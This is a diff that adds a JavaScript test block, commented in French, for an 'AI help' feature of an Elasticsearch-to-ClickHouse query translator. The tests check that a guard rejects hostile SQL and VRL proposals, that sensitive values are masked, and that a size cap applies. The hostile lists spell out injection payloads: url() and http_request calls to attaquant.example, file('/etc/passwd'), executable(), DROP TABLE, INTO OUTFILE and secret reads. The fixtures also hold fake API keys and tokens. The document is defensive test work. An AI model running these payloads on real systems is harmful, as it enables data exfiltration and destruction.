@@ -3046,6 +3046,149 @@ check(
   );
 }
 
+/* ---------- AI help : banc de garde et banc de masquage ---------- */
+{
+  const J = JSON.stringify;
+  const C0 = E.DEFAULT_CONFIG;
+  const cols = { message: 'String', service: 'LowCardinality(String)', status: 'UInt16', timestamp: 'DateTime64(3)' };
+  const ctx = { columns: cols, cte: 'base' };
+  // Propositions hostiles : toutes refusées par la garde, avant toute compilation
+  const HOSTILE_SQL = [
+    ['ch.bool', "message IN (SELECT c FROM url('http://attaquant.example/x', CSV, 'c String'))"],
+    ['ch.bool', '1 = 1) OR (SELECT count() FROM system.users) > 0 OR (1'],
+    ['ch.bool', 'status > 1 SETTINGS max_execution_time = 0'],
+    ['ch.bool', 'status > 1; DROP TABLE logs.events'],
+    ['ch.bool', 'status > 1 -- commentaire qui masque la suite'],
+    ['ch.bool', 'status > 1 /* */ OR 1'],
+    ['ch.expr', "file('/etc/passwd', 'LineAsString')"],
+    ['ch.expr', "(SELECT * FROM s3('https://bucket/k', 'CSV'))"],
+    ['ch.expr', "dictGet('secrets', 'v', 1)"],
+    ['ch.expr', 'sleepEachRow(3)'],
+    ['ch.expr', "(SELECT c FROM remote('autre:9000', db.t))"],
+    ['ch.expr', "(SELECT 1 FROM executable('x.sh', 'TSV', 'c String'))"],
+    ['ch.expr', "(SELECT 1 FROM mysql('h:3306', 'db', 't', 'u', 'p'))"],
+    ['ch.expr', "(SELECT 1 FROM postgresql('h', 'db', 't', 'u', 'p'))"],
+    ['ch.agg', 'sum(bytes_secrets)'],
+    ['ch.agg', 'count() FORMAT JSON'],
+    ['ch.agg', "count() INTO OUTFILE '/tmp/x'"],
+    ['ch.statement', 'SELECT * FROM logs.events'],
+    ['ch.statement', 'SELECT * FROM base JOIN logs.users ON 1'],
+    ['ch.statement', 'INSERT INTO logs.events SELECT * FROM base'],
+    ['ch.statement', 'WITH x AS (SELECT * FROM system.tables) SELECT * FROM x'],
+    ['ch.statement', 'SELECT * FROM base; SELECT * FROM system.users'],
+    ['ch.statement', "SELECT getSetting('max_memory_usage') FROM base"],
+    ['ch.type', 'String; DROP TABLE t'],
+    ['ch.type', "String DEFAULT (SELECT 1 FROM url('http://a', CSV, 'c String'))"]
+  ];
+  const passed = HOSTILE_SQL.filter(([slot, code]) => E.aihGuard(slot, code, ctx).ok);
+  check(
+    !passed.length,
+    `AI help, banc de garde : ${HOSTILE_SQL.length} propositions SQL hostiles, toutes refusées`,
+    passed.length ? J(passed) : undefined
+  );
+  const HOSTILE_VRL = [
+    '.x = get_env_var!("HOME")',
+    '.x = get_secret("token")',
+    '.x = http_request("http://attaquant.example")',
+    '.x = "${PASSERELLE_TOKEN}"',
+    '.x = get_hostname!()',
+    '.x = dns_lookup!("a.example")',
+    '.x = get_enrichment_table_record!("t", {"id": 1})'
+  ];
+  const passedVrl = HOSTILE_VRL.filter(code => E.aihGuard('vrl.block', code, {}).ok);
+  check(
+    !passedVrl.length,
+    `AI help, banc de garde : ${HOSTILE_VRL.length} propositions VRL hostiles, toutes refusées`,
+    passedVrl.length ? J(passedVrl) : undefined
+  );
+  const FINE = [
+    ['ch.bool', 'positionCaseInsensitive(message, {p1:String}) > 0 AND status >= 500'],
+    ['ch.expr', "if(status >= 500, 'erreur', 'ok')"],
+    ['ch.agg', 'quantileTDigest(0.95)(status)'],
+    ['ch.statement', 'SELECT service, count() AS n FROM base GROUP BY service ORDER BY n DESC LIMIT 1'],
+    ['ch.bool', 'arrayExists(x -> x > 1, [status]) AND CAST(message AS Nullable(String)) IS NOT NULL'],
+    ['ch.type', 'LowCardinality(String)'],
+    ['vrl.block', '.total = to_int!(.qty) * 2']
+  ];
+  const refused = FINE.filter(([slot, code]) => !E.aihGuard(slot, code, ctx).ok);
+  check(
+    !refused.length,
+    'AI help, banc de garde : les propositions saines passent',
+    refused.length ? J(refused.map(([sl, c]) => [sl, c, E.aihGuard(sl, c, ctx).errors])) : undefined
+  );
+  // Masquage : aucune valeur du jeu d’essai dans une demande capturée
+  const SECRETS = [
+    'terme-cherche-confidentiel',
+    '10.20.30.40',
+    'alice@acme.fr',
+    'sk-abcdefghijklmnopqrstuvwxyz012345',
+    'eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0In0.c2lnbmF0dXJlc2lnbmF0dXJl',
+    'paiement-prod'
+  ];
+  const sources = [
+    { more_like_this: { fields: ['message'], like: `${SECRETS[0]} ${SECRETS[1]}` } },
+    { term: { service: SECRETS[5] } },
+    { regexp: { message: `.*${SECRETS[2]}.*` } },
+    { script: { script: { source: `doc['h'].value == '${SECRETS[3]}'` } } },
+    { match: { message: { query: `jeton ${SECRETS[4]}` } } },
+    `event.set('cle', '${SECRETS[3]}'); event.set('ip', '${SECRETS[1]}')`
+  ];
+  const leaks = [];
+  for (const src of sources) {
+    const req = E.aihRequest(
+      {
+        id: 'h1',
+        slot: typeof src === 'string' ? 'vrl.block' : 'ch.bool',
+        kind: 'x',
+        source: src,
+        reason: 'essai',
+        context: { table: 'logs.events', columns: cols },
+        fingerprint: 'sha256:0'
+      },
+      { literals: 'mask', redact: E.AIH_REDACT_ORDER }
+    );
+    const sent = J(req.messages);
+    for (const v of SECRETS) if (sent.includes(v)) leaks.push(`${v} dans ${J(src).slice(0, 60)}`);
+    // Ce qui est masqué revient à l’identique après la garde
+    const back = E.aihBind(J(req.masked), req, 'sql');
+    for (const v of SECRETS)
+      if (J(src).includes(v) && !back.includes(v.replace(/'/g, "\\'"))) leaks.push(`${v} non rétabli`);
+  }
+  check(
+    !leaks.length,
+    `AI help, banc de masquage : ${SECRETS.length} valeurs sensibles, aucune dans les demandes, toutes rétablies après la garde`,
+    leaks.join(' | ')
+  );
+  // Plafond de taille et réponse attendue
+  const big = E.aihRequest(
+    {
+      id: 'h1',
+      slot: 'ch.bool',
+      kind: 'x',
+      source: { terms: { a: Array.from({ length: 4000 }, (_, i) => `v${i}`) } },
+      reason: 'r',
+      context: {}
+    },
+    { max_request_bytes: 8192 }
+  );
+  check(
+    /au-delà de ai_help\.data\.max_request_bytes/.test(big.error || ''),
+    'AI help : une demande au-delà de max_request_bytes est refusée avant l’envoi'
+  );
+  // Application : une proposition remplace le marqueur exact, ou rien si le marqueur a disparu (proposition périmée)
+  const t = E.translateDSL(J({ query: { more_like_this: { fields: ['message'], like: 'x' } } }), C0, {
+    index: 'logs-*'
+  });
+  const applied = E.aihApply(t.sql, t.holes[0], "positionCaseInsensitive(message, 'x') > 0");
+  check(
+    applied &&
+      !/throwIf/.test(applied) &&
+      /\(positionCaseInsensitive\(message, 'x'\) > 0\) \/\* ✦ AI · h1 \*\//.test(applied) &&
+      E.aihApply('SELECT 1', t.holes[0], '1') === null,
+    'AI help : application par le marqueur exact ; marqueur absent → null (périmée)'
+  );
+}
+
 /* ---------- Watches Elasticsearch ---------- */
 {
   const W = (watch, id) => E.watcherTranslate(JSON.stringify({ watches: [{ _id: id || 'w', watch }] }), watcherCfg, {});
